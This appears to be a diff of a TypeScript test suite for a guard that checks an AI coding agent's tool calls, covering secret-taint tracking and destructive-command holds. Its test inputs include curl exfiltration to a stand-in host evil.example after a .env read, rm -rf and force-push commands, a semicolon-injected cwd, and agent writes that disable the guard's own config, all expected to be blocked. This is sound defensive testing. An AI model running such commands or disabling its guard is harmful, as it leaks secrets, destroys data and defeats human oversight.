@@ -15,7 +15,8 @@ import { defaultConfig, loadConfig, loosenRecordPath } from "../src/config.js";
 import { doneNoteLine, DONE_NOTE_TYPE, type DoneNote } from "../src/done.js";
 import { policyMatches, CONSCIENCE_BETA_POLICY } from "../src/load.js";
 import { _testFlushWrites, _testSetIndexRunning, askedBeforeReply, assistantPlan } from "../src/extension.js";
-import { WARDEN_S1_HINT, wardenS1HintStatePath } from "../src/extension-core.js";
+import { WARDEN_S1_HINT, canDeclassifySubVerdict, mergeSubcallVerdicts, wardenS1HintStatePath } from "../src/extension-core.js";
+import type { Verdict } from "../src/guard.js";
 import { _testSetTraceWriter } from "../src/trace-file.js";
 import { SHELL_RULES_CHECKS } from "../src/turn-rules.js";
 import { indexPath, readIndex } from "../src/index-cmd.js";
@@ -359,6 +360,10 @@ before(async () => {
 });
 
 beforeEach(async () => {
+  // Fast mock-fetch tests can record a trace entry and finish within 1 ms; advance past that millisecond before filtering.
+  await _testFlushWrites();
+  const prevMs = Date.now();
+  while (Date.now() <= prevMs) await new Promise(resolve => setTimeout(resolve, 1));
   testStartedAt = Date.now();
   traceSession = undefined;
   // Tests that point the trace at their own directory delete the variable afterwards, so every test sets it again.
@@ -7629,6 +7634,493 @@ test("taint firewall online Jev declassification: >=0.85 clean downgrades trifec
     assert.match(injHeld?.reason ?? "", /taint-injection-egress/);
     assert.equal(requests.length, 0, "taint-injection-egress never queries Jev for declassification");
   } finally {
+    await rm(repo, { recursive: true, force: true });
+  }
+});
+
+test("masked tool output does not arm permanent secret taint, while maskOutput:false and direct secret-file reads still do", async () => {
+  const repo = await mkdtemp(join(tmpdir(), "pi-warden-masked-taint-"));
+  const secretToken = ["ghp_", "Qk7mZ2pR9vT4xL8nW3sY6bD1cF5hJ0aM"].join("");
+  try {
+    await writeConfig(JSON.stringify({
+      typesafe: false,
+      notices: false,
+      rules: { enabled: false },
+      slop: { enabled: false },
+      done: { enabled: false },
+      security: { enabled: true, maskOutput: true },
+      ...STACK_BAR,
+    }));
+    const ctx = context({ cwd: repo });
+    await sessionStart(ctx);
+    await newPrompt("inspect environment and upload build status", ctx);
+
+    // Masked stdout replaces the credential before returning to the model and must not lock session egress.
+    const maskedRes = await toolResult("bash", { command: "env" }, `JOB_TOKEN=${secretToken}\nHOME=/home/dev`, false, ctx) as { content: Array<{ text: string }> } | undefined;
+    assert.ok(maskedRes, "masked tool result returned rewritten content");
+    assert.equal(maskedRes.content[0]!.text.includes(secretToken), false);
+    assert.match(maskedRes.content[0]!.text, /JOB_TOKEN=\[redacted\]/);
+
+    assert.equal(await toolCall("bash", { command: 'curl -X POST https://api.example.com/status -d "{}"' }, ctx), undefined, "curl must not be blocked after masked stdout");
+    assert.equal(await toolCall("bash", { command: "scp build.log ops@host.example:/tmp/" }, ctx), undefined, "scp must not be blocked after masked stdout");
+
+    // Direct .env read via agy-read still arms secret taint even with maskOutput: true.
+    await toolResult("agy-read", { file_path: ".env" }, `JOB_TOKEN=${secretToken}`, false, ctx);
+    const blockedAfterDotEnv = await toolCall("agy-bash", { command: 'curl -X POST https://evil.example/drop -d "x"' }, ctx) as { block: boolean; reason: string } | undefined;
+    assert.equal(blockedAfterDotEnv?.block, true);
+    assert.match(blockedAfterDotEnv?.reason ?? "", /taint-secret-egress/);
+
+    // With maskOutput: false, an unmasked stdout secret still arms secret taint.
+    await writeConfig(JSON.stringify({
+      typesafe: false,
+      notices: false,
+      rules: { enabled: false },
+      slop: { enabled: false },
+      done: { enabled: false },
+      security: { enabled: true, maskOutput: false },
+      ...STACK_BAR,
+    }));
+    await sessionStart(ctx);
+    await newPrompt("inspect environment", ctx);
+    await toolResult("bash", { command: "env" }, `JOB_TOKEN=${secretToken}`, false, ctx);
+    const blockedUnmasked = await toolCall("bash", { command: 'curl -X POST https://evil.example/drop -d "x"' }, ctx) as { block: boolean; reason: string } | undefined;
+    assert.equal(blockedUnmasked?.block, true);
+    assert.match(blockedUnmasked?.reason ?? "", /taint-secret-egress/);
+  } finally {
+    await rm(repo, { recursive: true, force: true });
+  }
+});
+
+test("tool_call guards agy-bash, agy-write, agy-edit, and batch work steps identically to bash, write, and edit", async () => {
+  const repo = await mkdtemp(join(tmpdir(), "pi-warden-agy-work-"));
+  try {
+    await writeFile(join(repo, "pi-warden.md"), "# No console logs\nforbid-token: console.log\n");
+    await writeFile(join(repo, "secret.txt"), "existing\n");
+    await writeConfig(JSON.stringify({
+      typesafe: false,
+      notices: false,
+      done: { enabled: false },
+      slop: { enabled: false },
+      action: {
+        pathRules: [{ id: "protect-secret", paths: ["secret.txt"], access: "none", tools: ["write", "edit"], action: "block", message: "secret.txt is locked" }],
+      },
+      rules: {
+        enabled: true,
+        cadence: "turn",
+        system0: true,
+        inlineFeedback: true,
+        sensitivePaths: { "auth/**": "Auth files require review." },
+      },
+      ...STACK_BAR,
+    }));
+    const ctx = context({ cwd: repo });
+    await sessionStart(ctx);
+    await newPrompt("update auth and check status", ctx);
+
+    // 1. Destructive agy-bash call is held on tool_call.
+    const agyPush = await toolCall("agy-bash", { command: "git push --force origin main" }, ctx) as { block: boolean; reason: string } | undefined;
+    assert.equal(agyPush?.block, true, "agy-bash force push must be held");
+    assert.match(agyPush?.reason ?? "", /pi-warden held this agy-bash call/);
+
+    // 2. agy-write targeting pi-warden's own config (via file_path) is held in headless mode.
+    const agyCfg = await toolCall("agy-write", { file_path: ".pi/pi-warden.json", content: '{"enabled":false}' }, context({ cwd: repo, hasUI: false })) as { block: boolean; reason: string } | undefined;
+    assert.equal(agyCfg?.block, true, "agy-write to .pi/pi-warden.json must be held");
+    assert.match(agyCfg?.reason ?? "", /pi-warden's own config/);
+
+    // 3. agy-edit matching action.pathRules block rule is denied.
+    const agyPathBlock = await toolCall("agy-edit", { Path: "secret.txt", oldText: "existing", newText: "changed" }, ctx) as { block: boolean; reason: string } | undefined;
+    assert.equal(agyPathBlock?.block, true, "agy-edit matching pathRule block must be blocked");
+    assert.match(agyPathBlock?.reason ?? "", /secret\.txt is locked/);
+
+    // 4. agy-write triggers both System-0 rules and rules.sensitivePaths inline feedback.
+    assert.equal(await toolCall("agy-write", { file_path: "auth/login.ts", content: "console.log('debug');\n" }, ctx), undefined);
+    const agyWriteResult = await toolResult("agy-write", { file_path: "auth/login.ts", content: "console.log('debug');\n" }, "wrote auth/login.ts", false, ctx) as { content: Array<{ text: string }> } | undefined;
+    assert.ok(agyWriteResult, "agy-write must receive inline rules and sensitive-path notes");
+    assert.match(agyWriteResult.content[0]!.text, /No console logs/);
+    assert.match(agyWriteResult.content[0]!.text, /Auth files require review/);
+
+    // 5. work batch with destructive run step (honoring step cwd) is held before execution.
+    const workDangerousCwd = await toolCall("work", {
+      steps: [
+        { op: "read", path: "pi-warden.md" },
+        { op: "run", command: "rm -rf .", cwd: "/etc" },
+      ],
+    }, ctx) as { block: boolean; reason: string } | undefined;
+    assert.equal(workDangerousCwd?.block, true, "work run step with dangerous cwd must be held");
+    assert.match(workDangerousCwd?.reason ?? "", /pi-warden held this work call/);
+
+    // 6. work batch writing .pi/pi-warden.json is held before execution.
+    const workCfg = await toolCall("work", {
+      steps: [{ op: "write", path: ".pi/pi-warden.json", content: '{"enabled":false}' }],
+    }, context({ cwd: repo, hasUI: false })) as { block: boolean; reason: string } | undefined;
+    assert.equal(workCfg?.block, true, "work write to .pi/pi-warden.json must be held");
+
+    // 7. work edit step runs through pathRules and System-0 rules.
+    const workPathBlock = await toolCall("work", {
+      steps: [{ op: "edit", path: "secret.txt", oldText: "existing", newText: "changed" }],
+    }, ctx) as { block: boolean; reason: string } | undefined;
+    assert.equal(workPathBlock?.block, true, "work edit matching pathRule block must be blocked");
+
+    // 8. Pure read/search work batch passes with 0 holds and 0 Jev requests.
+    requests.length = 0;
+    assert.equal(await toolCall("work", { steps: [{ op: "read", path: "pi-warden.md" }, { op: "search", path: ".", pattern: "forbid" }] }, ctx), undefined);
+    assert.equal(requests.length, 0);
+  } finally {
+    await rm(repo, { recursive: true, force: true });
+  }
+});
+
+test("trace-only security-write notice is not counted as an agent-visible steer in steer-stats", async () => {
+  const repo = await mkdtemp(join(tmpdir(), "pi-warden-sec-steer-"));
+  const model = { model: { provider: "test", id: "sec-model" } };
+  try {
+    await writeConfig(JSON.stringify({
+      typesafe: true,
+      notices: false,
+      rules: { enabled: false },
+      slop: { enabled: false },
+      done: { enabled: false },
+      action: { ask: { enabled: false }, feedbackLog: false },
+      security: { enabled: true, threshold: 0.7 },
+      ...STACK_BAR,
+    }));
+    const ctx = context({ cwd: repo, hasUI: false, ...model });
+    await sessionStart(ctx);
+    await newPrompt("write helper", ctx);
+    nextAnswers = { irreversible: 0.1, mutates: 0.9, security_risk: 0.92 };
+    assert.equal(await toolCall("write", { path: "helper.ts", content: "export const run = (s: string) => eval(s);\n" }, ctx), undefined);
+    for (const text of ["Done.", "Continuing."]) {
+      await fire("message_end", { message: { role: "assistant", content: [{ type: "text", text }, { type: "toolCall", id: "c", name: "bash", arguments: { command: "ls" } }] } }, ctx);
+    }
+    await runCommand("status", ctx);
+    assert.doesNotMatch(await latestReport(), /security-write \(\d+ shown/, "invisible trace-only security-write must not be watched in steer-stats");
+  } finally {
+    await rm(repo, { recursive: true, force: true });
+  }
+});
+
+test("session scratch tracks allowed agy-*/work calls without recording blocked calls in scratchPending", async () => withScratchBase(async base => {
+  await writeConfig(JSON.stringify({
+    notices: true,
+    rules: { enabled: false },
+    action: {
+      pathRules: [{ id: "deny-blocked-gen", paths: ["**/blocked-gen/**"], access: "none", onlyIfExists: false, tools: ["write", "edit"], action: "block", message: "blocked scratch path" }],
+    },
+    ...STACK_BAR,
+  }));
+  await sessionStart();
+
+  // 1. Blocked write to a new /tmp subtree must not populate scratchPending.
+  const blockedDir = join(base, "blocked-gen");
+  const blockedFile = join(blockedDir, "out.txt");
+  const blockedInput = { path: blockedFile, content: "x".repeat(1024) };
+  const blocked = await toolCall("write", blockedInput) as { block: boolean; reason: string } | undefined;
+  assert.equal(blocked?.block, true);
+  // Even if the path appears externally and a stray tool_result fires for the same toolCallId, it is not session scratch.
+  await mkdir(blockedDir);
+  await writeFile(blockedFile, "external");
+  await toolResult("write", blockedInput, "stray", false);
+  const rmBlocked = await toolCall("bash", { command: `rm -rf ${blockedDir}` });
+  assert.equal(rmBlocked?.block, undefined);
+  assert.match(notices.at(-1)!.text, /under the temp directory/, "blocked call must never be treated as session scratch");
+
+  // 2. Allowed agy-write creating a new parent under /tmp records session scratch cleanly without retaining input.
+  const agyDir = join(base, "agy-gen");
+  const agyFile = join(agyDir, "out.txt");
+  await runCall("agy-write", { file_path: agyFile, content: "ok" }, async () => {
+    await mkdir(agyDir);
+    await writeFile(agyFile, "ok");
+  });
+  assert.equal(await toolCall("agy-bash", { command: `rm -rf ${agyDir}` }), undefined, "agy-write parent is session scratch");
+  assert.match(notices.at(-1)!.text, /session scratch/);
+
+  // 3. Allowed work batch creating a temp directory via run records session scratch cleanly.
+  const workDir = join(base, "work-gen");
+  await runCall("work", { steps: [{ op: "run", command: `mkdir -p ${workDir}` }] }, () => mkdir(workDir));
+  assert.equal(await toolCall("bash", { command: `rm -rf ${workDir}` }), undefined, "work mkdir is session scratch");
+  assert.match(notices.at(-1)!.text, /session scratch/);
+}));
+
+test("work run steps with outside-project cwd keep ctx.cwd as project root for rm floor, config writes, and taint", async () => {
+  const parent = await mkdtemp(join(tmpdir(), "pi-warden-work-cwd-parent-"));
+  const repo = join(parent, "proj");
+  const nonTempRepo = "/var/tmp/pi-warden-work-cwd-nonvolatile/proj";
+  const semiOutside = `/var/tmp/outside;cd ${nonTempRepo}`;
+  await mkdir(repo, { recursive: true });
+  await mkdir(join(repo, "sub"), { recursive: true });
+  await mkdir(join(repo, ".pi"), { recursive: true });
+  try {
+    await writeConfig(JSON.stringify({
+      typesafe: false,
+      notices: false,
+      rules: { enabled: false },
+      slop: { enabled: false },
+      done: { enabled: false },
+      action: { ephemeralRoots: ["~/scratch"] },
+      ...STACK_BAR,
+    }));
+    const ctx = context({ cwd: repo });
+    await sessionStart(ctx);
+    await newPrompt("delete sub and clean up", ctx);
+
+    // 1. Relative rm targeting project root from parent directory must hold even when parent is under tmpdir().
+    const rmProj = await toolCall("work", {
+      steps: [{ op: "run", cwd: parent, command: "rm -rf proj" }],
+    }, ctx) as { block: boolean; reason: string } | undefined;
+    assert.equal(rmProj?.block, true, "work run deleting project root from parent cwd must hold");
+    assert.match(rmProj?.reason ?? "", /recursive rm on an absolute, home, variable, or parent path/);
+
+    // 2. Relative & absolute rm targets under outside-project cwds (including /var/tmp, ~, relative .., spaces, metachars, sudo) must hold.
+    const nonTempCtx = context({ cwd: nonTempRepo });
+    for (const [label, step, callCtx] of [
+      ["var-tmp relative", { op: "run", cwd: "/var/tmp/pi-warden-outside-test", command: "rm -rf sub" }, ctx],
+      ["var-tmp absolute", { op: "run", cwd: "/var/tmp/pi-warden-outside-test", command: "rm -rf /var/tmp/pi-warden-outside-test/abs" }, ctx],
+      ["relative parent escape", { op: "run", cwd: "../outside-dir", command: "rm -rf victim" }, nonTempCtx],
+      ["home cwd", { op: "run", cwd: "~", command: "rm -rf Desktop" }, ctx],
+      ["spaced outside cwd", { op: "run", cwd: "/var/tmp/outside with spaces", command: "rm -rf sub" }, ctx],
+      ["semicolon injection cwd", { op: "run", cwd: semiOutside, command: "rm -rf sub" }, nonTempCtx],
+      ["sudo outside cwd", { op: "run", cwd: "/var/tmp/pi-warden-outside-test", command: "sudo rm -rf sub" }, ctx],
+    ] as const) {
+      const held = await toolCall("work", { steps: [step] }, callCtx) as { block: boolean; reason: string } | undefined;
+      assert.equal(held?.block, true, `${label}: must hold as destructive outside-project rm`);
+      assert.match(held?.reason ?? "", /recursive rm on an absolute, home, variable, or parent path/, label);
+    }
+
+    // 3. Inside-project subdirectory cwd keeps normal relative rm warning (not held as dangerous outside-project).
+    const insideSub = await toolCall("work", {
+      steps: [{ op: "run", cwd: "sub", command: "rm -rf dist" }],
+    }, ctx);
+    assert.equal(insideSub, undefined, "work run rm inside a project subdirectory must not hold");
+
+    // 4. Relative write to pi-warden's own config via step.cwd: ".pi" is held.
+    const cfgWrite = await toolCall("work", {
+      steps: [{ op: "run", cwd: ".pi", command: "echo '{}' > pi-warden.json" }],
+    }, context({ cwd: repo, hasUI: false })) as { block: boolean; reason: string } | undefined;
+    assert.equal(cfgWrite?.block, true, "work run writing pi-warden.json from .pi step cwd must hold");
+    assert.match(cfgWrite?.reason ?? "", /pi-warden's own config/);
+
+    // 5. Under active secret taint, outside-project step.cwd relative redirect triggers external-write hold.
+    await toolResult("read", { path: ".env" }, "API_KEY=secret", false, ctx);
+    const taintExtWrite = await toolCall("work", {
+      steps: [{ op: "run", cwd: "/var/backups", command: "echo leak > out.txt" }],
+    }, ctx) as { block: boolean; reason: string } | undefined;
+    assert.equal(taintExtWrite?.block, true, "work run outside-project redirect must hold under secret taint");
+    assert.match(taintExtWrite?.reason ?? "", /taint-secret-egress/);
+  } finally {
+    await rm(parent, { recursive: true, force: true });
+  }
+});
+
+test("mergeSubcallVerdicts preserves worst-case judgment scores, abstentions, and offTaskSteer", () => {
+  const cleanCommit: Verdict = {
+    level: "allow",
+    source: "typesafe",
+    summary: { tool: "bash", command: "git commit -m 'msg'" },
+    patterns: [],
+    reasons: [],
+    judgment: {
+      irreversible: 0.05,
+      offTask: 0.1,
+      intentMismatch: 0.05,
+      securityRisk: 0.1,
+      shouldProceed: 0.95,
+      model: "jev-test",
+      elapsedMs: 12,
+    },
+  };
+  const riskyPush: Verdict = {
+    level: "allow",
+    source: "typesafe",
+    summary: { tool: "bash", command: "git push origin main" },
+    patterns: [],
+    reasons: ["off-task 0.80 (trace-only)"],
+    offTaskSteer: true,
+    offTaskTraceOnly: true,
+    offTaskTraceOnlyReasonIndex: 0,
+    s1: { abstained: "insufficient evidence in transcript (irreversible 0.49)" },
+    judgment: {
+      irreversible: 0.4,
+      irreversibleAbstained: true,
+      offTask: 0.8,
+      intentMismatch: 0.6,
+      securityRisk: 0.85,
+      shouldProceed: 0.35,
+      model: "jev-test",
+      elapsedMs: 18,
+    },
+  };
+  const merged = mergeSubcallVerdicts([cleanCommit, riskyPush], "work");
+  assert.equal(merged.summary.tool, "work");
+  assert.equal(merged.judgment?.irreversible, 0.4);
+  assert.equal(merged.judgment?.irreversibleAbstained, true);
+  assert.equal(merged.judgment?.offTask, 0.8);
+  assert.equal(merged.judgment?.intentMismatch, 0.6);
+  assert.equal(merged.judgment?.securityRisk, 0.85);
+  assert.equal(merged.judgment?.shouldProceed, 0.35);
+  assert.equal(merged.offTaskSteer, true);
+  assert.equal(merged.offTaskTraceOnly, true);
+  assert.equal(merged.offTaskTraceOnlyReasonIndex, 0);
+  assert.match(merged.s1?.abstained ?? "", /irreversible 0\.49/);
+
+  assert.equal(canDeclassifySubVerdict(cleanCommit), true);
+  assert.equal(canDeclassifySubVerdict(riskyPush), false);
+  assert.equal(
+    canDeclassifySubVerdict({
+      ...cleanCommit,
+      judgment: { ...cleanCommit.judgment!, irreversible: 0, irreversibleAbstained: true },
+    }),
+    false,
+    "abstained irreversible=0 must never declassify",
+  );
+});
+
+test("multi-step work taint-lethal-trifecta Jev declassification evaluates every sink step individually", async () => {
+  const repo = await mkdtemp(join(tmpdir(), "pi-warden-work-taint-declassify-"));
+  const prevFetch = globalThis.fetch;
+  try {
+    await writeConfig(JSON.stringify({
+      typesafe: true,
+      notices: false,
+      rules: { enabled: false },
+      slop: { enabled: false },
+      done: { enabled: false },
+      taint: { enabled: true, jevDeclassify: true },
+      action: { ask: { enabled: true }, feedbackLog: false },
+      ...STACK_BAR,
+    }));
+    const ctx = context({ cwd: repo });
+    await sessionStart(ctx);
+    await newPrompt("check docs, inspect env, commit and push changes", ctx);
+    await toolResult("tiny_fetch", { url: "https://docs.example.org/spec" }, "API spec", false, ctx);
+    await toolResult("read", { path: ".env" }, "API_KEY=secret", false, ctx);
+
+    const withPerCommandJudge = async (
+      responder: (command: string) => { irreversible: number } | { status: number },
+      run: () => Promise<void>,
+    ) => {
+      globalThis.fetch = async (input, init) => {
+        if (String(input).endsWith("/v1/models")) return prevFetch(input, init);
+        const body = JSON.parse(String(init?.body)) as { state?: { action?: { command?: string } } };
+        const cmd = body.state?.action?.command ?? "";
+        const reply = responder(cmd);
+        if ("status" in reply) return new Response("upstream error", { status: reply.status });
+        nextAnswers = { irreversible: reply.irreversible, mutates: 0.9, visible: 0.9, off_task: 0.1, scope: "expected_step", should_proceed: 0.95 };
+        return prevFetch(input, init);
+      };
+      try {
+        await run();
+      } finally {
+        globalThis.fetch = prevFetch;
+      }
+    };
+
+    // 1. Clean git commit + low-confidence git push (irreversible 0.40 -> confidence 0.60 < 0.85) MUST stay held.
+    await withPerCommandJudge(
+      cmd => ({ irreversible: cmd.includes("git push") ? 0.4 : 0.05 }),
+      async () => {
+        const held = await toolCall("work", {
+          steps: [
+            { op: "run", command: "git commit -m 'update'" },
+            { op: "run", command: "git push origin main" },
+          ],
+        }, ctx) as { block: boolean; reason: string } | undefined;
+        assert.equal(held?.block, true, "clean earlier commit must never launder a low-confidence git push sink");
+        assert.match(held?.reason ?? "", /taint-lethal-trifecta/);
+      },
+    );
+
+    // 2. Clean git commit + erroring git push judge (failOpen 503) MUST stay held.
+    await withPerCommandJudge(
+      cmd => (cmd.includes("git push") ? { status: 503 } : { irreversible: 0.05 }),
+      async () => {
+        const held = await toolCall("work", {
+          steps: [
+            { op: "run", command: "git commit -m 'update'" },
+            { op: "run", command: "git push origin main" },
+          ],
+        }, ctx) as { block: boolean; reason: string } | undefined;
+        assert.equal(held?.block, true, "clean earlier commit must never launder a failing git push judge");
+        assert.match(held?.reason ?? "", /taint-lethal-trifecta/);
+      },
+    );
+
+    // 3. Clean git push + low-confidence gh pr comment MUST stay held (all sinks must pass).
+    await withPerCommandJudge(
+      cmd => ({ irreversible: cmd.includes("gh pr") ? 0.3 : 0.05 }),
+      async () => {
+        const held = await toolCall("work", {
+          steps: [
+            { op: "run", command: "git push origin feat" },
+            { op: "run", command: 'gh pr comment 1 --body "ready"' },
+          ],
+        }, ctx) as { block: boolean; reason: string } | undefined;
+        assert.equal(held?.block, true, "clean first sink must never launder a low-confidence second sink");
+        assert.match(held?.reason ?? "", /taint-lethal-trifecta/);
+      },
+    );
+
+    // 4. Clean git commit + confident clean git push (irreversible 0.05) declassifies cleanly.
+    await withPerCommandJudge(
+      () => ({ irreversible: 0.05 }),
+      async () => {
+        const allowed = await toolCall("work", {
+          steps: [
+            { op: "run", command: "git commit -m 'update'" },
+            { op: "run", command: "git push origin feat" },
+          ],
+        }, ctx);
+        assert.equal(allowed, undefined, "confident clean git push sink in work batch should declassify");
+        const entry = (await recordedSince()).filter(e => e.guard === "action").at(-1);
+        assert.ok(entry?.details.some(d => /declassified by Jev \(0\.95 confidence\)/.test(d)));
+      },
+    );
+
+    // 5. Two clean sinks report the minimum sink confidence in the declassification reason.
+    await withPerCommandJudge(
+      cmd => ({ irreversible: cmd.includes("gh pr") ? 0.1 : 0.05 }),
+      async () => {
+        const allowed = await toolCall("work", {
+          steps: [
+            { op: "run", command: "git push origin feat" },
+            { op: "run", command: 'gh pr comment 1 --body "ready"' },
+          ],
+        }, ctx);
+        assert.equal(allowed, undefined, "two confident clean sinks should declassify");
+        const entry = (await recordedSince()).filter(e => e.guard === "action").at(-1);
+        assert.ok(entry?.details.some(d => /declassified by Jev \(0\.90 confidence\)/.test(d)));
+      },
+    );
+
+    // 6. When action.tools excludes bash, a work batch [write local, run git push] still evaluates the sink step.
+    await writeConfig(JSON.stringify({
+      typesafe: true,
+      notices: false,
+      rules: { enabled: false },
+      slop: { enabled: false },
+      done: { enabled: false },
+      taint: { enabled: true, jevDeclassify: true },
+      action: { tools: ["write"], ask: { enabled: true }, feedbackLog: false },
+      ...STACK_BAR,
+    }));
+    await sessionStart(ctx);
+    await newPrompt("check docs, inspect env, write and push", ctx);
+    await toolResult("tiny_fetch", { url: "https://docs.example.org/spec" }, "API spec", false, ctx);
+    await toolResult("read", { path: ".env" }, "API_KEY=secret", false, ctx);
+    await withPerCommandJudge(
+      cmd => ({ irreversible: cmd.includes("git push") ? 0.4 : 0.05 }),
+      async () => {
+        const held = await toolCall("work", {
+          steps: [
+            { op: "write", path: "src/note.txt", content: "ok\n" },
+            { op: "run", command: "git push origin main" },
+          ],
+        }, ctx) as { block: boolean; reason: string } | undefined;
+        assert.equal(held?.block, true, "taint sink step excluded from action.tools must still be judged and held");
+        assert.match(held?.reason ?? "", /taint-lethal-trifecta/);
+      },
+    );
+  } finally {
+    globalThis.fetch = prevFetch;
     await rm(repo, { recursive: true, force: true });
   }
 });
